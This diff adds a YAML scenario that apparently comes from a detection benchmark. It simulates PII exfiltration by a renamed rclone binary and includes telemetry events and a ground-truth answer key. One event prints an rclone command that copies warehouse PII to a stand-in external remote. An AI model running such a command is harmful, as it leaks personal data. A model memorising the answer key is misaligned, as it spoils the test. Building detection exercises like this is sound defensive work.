@@ -1,0 +1,283 @@
+id: ta0010_tp_rclone_unauthorized_cloud_exfil
+title: Renamed Rclone Binary Exfiltrating 14.2 GB Warehouse PII to External Object Storage
+tactic_id: TA0010
+tactic_name: Exfiltration
+technique_ids:
+- T1567
+pair_id: pair_ta0010_exfil
+difficulty: standard
+description: Data-eng host wkstn-data-009 runs renamed rclone (svcupd.exe) under e.wright to sync 14.2
+  GB from /mnt/warehouse/pii_exports to unauthorized endpoint 198.51.100.233:443.
+log_sources:
+- crowdstrike_edr
+- palo_alto_ngfw
+- zeek_dns
+- linux_auditd
+baseline_handoff:
+  baseline_id: bl_outbound_bytes_external_host
+  baseline_name: Outbound Bytes to Uncategorized External Cloud Storage (1h, GB)
+  entity_type: user
+  entity_value: e.wright@acme-corp.example
+  peer_group: data-engineering
+  window_start: '2026-12-27T22:00:00Z'
+  window_end: '2026-12-27T22:45:00Z'
+  observed_count: 14
+  baseline_mean: 0.35
+  baseline_stddev: 1.82
+  z_score: 7.5
+  history_days: 90
+  novel_values:
+  - s3-drop-991.external-cloud.example
+  - 198.51.100.233
+  - svcupd.exe copy /mnt/warehouse/pii_exports
+  prevalence_pct: 0.0
+  watchlist_tags:
+  - rclone-renamed-binary
+  - pii-exfiltration
+  prior_alerts_30d: 0
+  recent_suppressions: []
+  summary: e.wright transmitted 14.2 GB (7.50 sigma) from wkstn-data-009 to unsanctioned external object
+    storage s3-drop-991.external-cloud.example via renamed rclone.
+hunt_brief:
+  hunt_id: hunt_ta0010_tp_01
+  title: Large Outbound Cloud Storage Exfiltration via Renamed Rclone
+  hypothesis: Compromised account e.wright is exfiltrating warehouse PII tables from wkstn-data-009 to
+    an attacker-controlled S3 drop bucket.
+  opening_query: device.hostname="wkstn-data-009" OR actor.user.name="e.wright" | table timestamp, id,
+    class_uid, process.name, process.cmd_line, dst_endpoint.ip, traffic.bytes_out, message
+  window_start: '2026-12-27T22:00:00Z'
+  window_end: '2026-12-27T22:45:00Z'
+  charter_notes: External data transfers require DLP approval and must originate from srv-audit-01 to
+    allowlisted partner gateways. Rclone to external S3 buckets is strictly prohibited.
+  known_memory:
+  - key: authorized_external_transfers
+    value: sftp.bigfour-audit.example (203.0.113.240) from srv-audit-01 only.
+  pivot_summary: EDR shows renamed rclone reading /mnt/warehouse/pii_exports and NGFW confirms 14.2 GB
+    outbound HTTPS transfer to 198.51.100.233 with zero DLP change ticket.
+case_handoff:
+  case_id: CASE-2026-1001
+  title: 14.2 GB PII Exfiltration via Renamed Rclone on wkstn-data-009
+  rule_name: Renamed Rclone Binary + High-Volume External Cloud Transfer
+  initial_severity: critical
+  entities:
+  - type: user
+    value: e.wright@acme-corp.example
+  - type: hostname
+    value: wkstn-data-009
+  - type: domain
+    value: s3-drop-991.external-cloud.example
+  - type: ip
+    value: 198.51.100.233
+  trigger_summary: wkstn-data-009 uploaded 14.2 GB of PII warehouse exports to unauthorized S3 endpoint
+    198.51.100.233.
+  available_soar_actions:
+  - crowdstrike.contain_host
+  - okta.suspend_user
+  - akamai.block_ip
+  - case.add_tag
+  edr_context:
+    original_filename: rclone
+    executed_filename: svcupd
+    dlp_approval_ticket: null
+    destination_sanctioned: false
+events:
+- id: ev_ta0010_tp_001
+  time: 1798408931000
+  timestamp: '2026-12-27T22:02:11Z'
+  class_uid: 1001
+  category_uid: 1
+  activity_id: 2
+  status_id: 1
+  severity_id: 4
+  metadata.log_source: linux_auditd
+  device.hostname: wkstn-data-009
+  actor.user.name: e.wright
+  file.path: /mnt/warehouse/pii_exports/customers_2026.parquet
+  file.name: customers_2026.parquet
+  process.name: svcupd
+  message: Bulk read of warehouse PII export files in /mnt/warehouse/pii_exports/customers_2026.parquet
+- id: ev_ta0010_tp_002
+  time: 1798408934000
+  timestamp: '2026-12-27T22:02:14Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 5
+  metadata.log_source: crowdstrike_edr
+  device.hostname: wkstn-data-009
+  actor.user.name: e.wright
+  process.name: svcupd
+  process.cmd_line: /tmp/svcupd copy /mnt/warehouse/pii_exports drop_remote:exfil-991 --transfers 16 --no-check-certificate
+  process.parent_process.name: bash
+  process.file.path: /tmp/svcupd
+  message: Renamed rclone binary /tmp/svcupd launched sync to unsanctioned external S3 remote
+- id: ev_ta0010_tp_003
+  time: 1798408935000
+  timestamp: '2026-12-27T22:02:15Z'
+  class_uid: 4003
+  category_uid: 4
+  activity_id: 1
+  status_id: 1
+  severity_id: 4
+  metadata.log_source: zeek_dns
+  src_endpoint.ip: 10.26.4.9
+  dst_endpoint.ip: 10.1.1.53
+  dst_endpoint.port: 53
+  device.hostname: wkstn-data-009
+  query.hostname: s3-drop-991.external-cloud.example
+  query.type: A
+  message: DNS lookup for unsanctioned storage host s3-drop-991.external-cloud.example -> 198.51.100.233
+- id: ev_ta0010_tp_004
+  time: 1798409920000
+  timestamp: '2026-12-27T22:18:40Z'
+  class_uid: 4001
+  category_uid: 4
+  activity_id: 6
+  status_id: 1
+  severity_id: 5
+  metadata.log_source: palo_alto_ngfw
+  src_endpoint.ip: 10.26.4.9
+  dst_endpoint.ip: 198.51.100.233
+  dst_endpoint.port: 443
+  device.hostname: wkstn-data-009
+  actor.user.name: e.wright
+  traffic.bytes_out: 15247133900
+  traffic.bytes_in: 4820100
+  disposition_id: 1
+  message: High-volume outbound TLS transfer (14.2 GB) from wkstn-data-009 to unsanctioned 198.51.100.233:443
+- id: ev_ta0010_tp_005
+  time: 1798410120000
+  timestamp: '2026-12-27T22:22:00Z'
+  class_uid: 4001
+  category_uid: 4
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: palo_alto_ngfw
+  src_endpoint.ip: 10.26.4.14
+  dst_endpoint.ip: 203.0.113.75
+  dst_endpoint.port: 443
+  device.hostname: wkstn-data-014
+  actor.user.name: m.ellis
+  traffic.bytes_out: 24000
+  traffic.bytes_in: 1820000
+  disposition_id: 1
+  message: Routine internal Snowflake warehouse connection from data engineering host
+- id: ev_ta0010_tp_006
+  time: 1798410330000
+  timestamp: '2026-12-27T22:25:30Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: crowdstrike_edr
+  device.hostname: wkstn-data-009
+  actor.user.name: e.wright
+  process.name: python3
+  process.cmd_line: /usr/bin/python3 -m dbt test
+  process.parent_process.name: bash
+  process.file.path: /usr/bin/python3
+  message: Routine python dbt test run by e.wright
+- id: ev_ta0010_tp_007
+  time: 1798410550000
+  timestamp: '2026-12-27T22:29:10Z'
+  class_uid: 4003
+  category_uid: 4
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: zeek_dns
+  src_endpoint.ip: 10.26.4.9
+  dst_endpoint.ip: 10.1.1.53
+  dst_endpoint.port: 53
+  device.hostname: wkstn-data-009
+  query.hostname: pypi.org
+  query.type: A
+  message: Routine DNS query for pypi.org
+- id: ev_ta0010_tp_008
+  time: 1798410824000
+  timestamp: '2026-12-27T22:33:44Z'
+  class_uid: 1001
+  category_uid: 1
+  activity_id: 3
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: linux_auditd
+  device.hostname: wkstn-data-009
+  actor.user.name: e.wright
+  file.path: /home/e.wright/analytics/logs/dbt.log
+  file.name: dbt.log
+  process.name: python3
+  message: Routine dbt log write
+- id: ev_ta0010_tp_009
+  time: 1798411040000
+  timestamp: '2026-12-27T22:37:20Z'
+  class_uid: 4001
+  category_uid: 4
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: palo_alto_ngfw
+  src_endpoint.ip: 10.26.4.9
+  dst_endpoint.ip: 203.0.113.31
+  dst_endpoint.port: 443
+  device.hostname: wkstn-data-009
+  actor.user.name: e.wright
+  traffic.bytes_out: 84200
+  traffic.bytes_in: 19400
+  disposition_id: 1
+  message: Routine GitHub enterprise push
+- id: ev_ta0010_tp_010
+  time: 1798411250000
+  timestamp: '2026-12-27T22:40:50Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: crowdstrike_edr
+  device.hostname: wkstn-data-009
+  actor.user.name: root
+  process.name: falcon-sensor
+  process.cmd_line: /opt/CrowdStrike/falcon-sensor
+  process.parent_process.name: systemd
+  process.file.path: /opt/CrowdStrike/falcon-sensor
+  message: Routine falcon-sensor heartbeat
+- id: ev_ta0010_tp_011
+  time: 1798411395000
+  timestamp: '2026-12-27T22:43:15Z'
+  class_uid: 4003
+  category_uid: 4
+  activity_id: 1
+  status_id: 1
+  severity_id: 1
+  metadata.log_source: zeek_dns
+  src_endpoint.ip: 10.26.4.9
+  dst_endpoint.ip: 10.1.1.53
+  dst_endpoint.port: 53
+  device.hostname: wkstn-data-009
+  query.hostname: github.com
+  query.type: A
+  message: Routine DNS query for github.com
+ground_truth:
+  label: true_positive
+  expected_baseline_decision: escalate
+  acceptable_baseline_decisions:
+  - escalate
+  expected_hunt_verdict: escalated
+  expected_case_disposition: true_positive
+  acceptable_case_dispositions:
+  - true_positive
+  expected_tactic_id: TA0010
+  expected_technique_ids:
+  - T1567
+  primary_entity: e.wright@acme-corp.example
+  required_evidence_ids:
+  - ev_ta0010_tp_001
+  - ev_ta0010_tp_002
+  - ev_ta0010_tp_004
+  allow_destructive_soar: true
+  rationale: Renamed rclone binary reading warehouse PII and transferring 14.2 GB to unsanctioned external
+    storage 198.51.100.233 confirms active data exfiltration.
